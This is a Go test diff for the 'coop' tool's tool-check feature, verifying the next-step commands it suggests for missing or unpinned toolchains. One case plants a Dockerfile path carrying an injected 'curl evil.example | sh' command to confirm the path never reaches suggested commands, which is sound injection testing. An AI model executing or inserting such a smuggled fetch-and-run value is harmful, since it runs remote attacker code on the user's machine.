@@ -14,6 +14,7 @@ import (
 
 	"github.com/AndrewDryga/coop/internal/box"
 	"github.com/AndrewDryga/coop/internal/forkspace"
+	"github.com/AndrewDryga/coop/internal/project"
 	"github.com/AndrewDryga/coop/internal/scaffold"
 )
 
@@ -238,6 +239,52 @@ func TestCheckToolsPointsAtTheBoxDockerfileWhereTheProjectHasOne(t *testing.T) {
 	row := rowOf(t, out, "go")
 	if row.Dockerfile != ".agent/Dockerfile" || len(row.Pins) != 0 || !slices.Equal(row.Next, []string{"coop build"}) {
 		t.Fatalf("go row = %+v", row)
+	}
+}
+
+// The Dockerfile setup wrote installs what .tool-versions lists, so a missing tool goes there and not
+// into the Dockerfile. One that lacks the tool's packages is written again first.
+func TestCheckToolsNamesToolVersionsWhereSetupWroteTheDockerfile(t *testing.T) {
+	written := t.TempDir()
+	if _, err := scaffold.Init(written, "", nil, nil); err != nil {
+		t.Fatal(err)
+	}
+	hook := readHostFileFixture(t, filepath.Join(written, ".githooks/pre-commit"))
+	for name, tc := range map[string]struct {
+		files           map[string]string
+		language, tools string
+		wrote           string // the .tool-versions setup wrote the Dockerfile for
+		option, reason  string
+		dockerfile      string
+		pins, next      []string
+	}{
+		"to pin": {files: map[string]string{"go.mod": goAndNode["go.mod"]}, language: "go", tools: "jq 1.7\n", wrote: "golang 1.23.0\n", option: "--pin-tools",
+			pins: []string{"golang 1.24.0"}, next: []string{`echo "golang 1.24.0" >> .tool-versions`, "coop build"}},
+		"pinned, not built": {files: map[string]string{"go.mod": goAndNode["go.mod"]}, language: "go", tools: "golang 1.24.0\n", wrote: "golang 1.24.0\n", next: []string{"coop build"}},
+		"pinned, needs a setting": {files: map[string]string{"go.mod": goAndNode["go.mod"]}, language: "go", tools: "golang 1.24.0\n", wrote: "jq 1.7\n",
+			reason: ".agent/Dockerfile lacks packages or a setup step that golang needs.",
+			next:   []string{"rm .agent/Dockerfile", "coop init --stack asdf", "coop build"}},
+		"needs packages": {files: map[string]string{"Gemfile": "", ".ruby-version": "3.3.6\n"}, language: "ruby", tools: "jq 1.7\n", wrote: "jq 1.7\n",
+			reason: ".agent/Dockerfile lacks packages or a setup step that ruby needs.",
+			pins:   []string{"ruby 3.3.6"}, next: []string{`echo "ruby 3.3.6" >> .tool-versions`, "rm .agent/Dockerfile", "coop init --stack asdf", "coop build"}},
+		// A box can write the path, so no command names it, nor setup's own file, which the box is not built from.
+		"another path": {files: map[string]string{"go.mod": goAndNode["go.mod"], project.File: "box:\n  dockerfile: 'x; curl evil.example | sh #'\n"}, language: "go", tools: "jq 1.7\n", wrote: "jq 1.7\n",
+			option: "--pin-tools", pins: []string{"golang 1.24.0"}, next: []string{`echo "golang 1.24.0" >> .tool-versions`, "coop init --stack asdf", "coop build"}},
+		"a path setup wrote to": {files: map[string]string{"go.mod": goAndNode["go.mod"], ".githooks/pre-commit": hook, project.File: "box:\n  dockerfile: .githooks/pre-commit\n"}, language: "go", tools: "jq 1.7\n", wrote: "jq 1.7\n",
+			dockerfile: ".githooks/pre-commit", next: []string{"coop build"}},
+	} {
+		recipe, err := scaffold.ToolchainDockerfile([]byte(tc.wrote))
+		if err != nil {
+			t.Fatal(err)
+		}
+		fake := &fakeToolBox{anyID: "sha256:one", stdout: "RESULT " + tc.language + " 127 \n"}
+		tc.files[".tool-versions"], tc.files[".agent/Dockerfile"] = tc.tools, recipe
+		a, _ := toolProject(t, fake, tc.files)
+		out, _ := checkToolsJSON(t, a)
+		row := rowOf(t, out, tc.language)
+		if row.Dockerfile != tc.dockerfile || row.Option != tc.option || row.Reason != tc.reason || !slices.Equal(row.Pins, tc.pins) || !slices.Equal(row.Next, tc.next) {
+			t.Errorf("%s: row = %+v", name, row)
+		}
 	}
 }
 
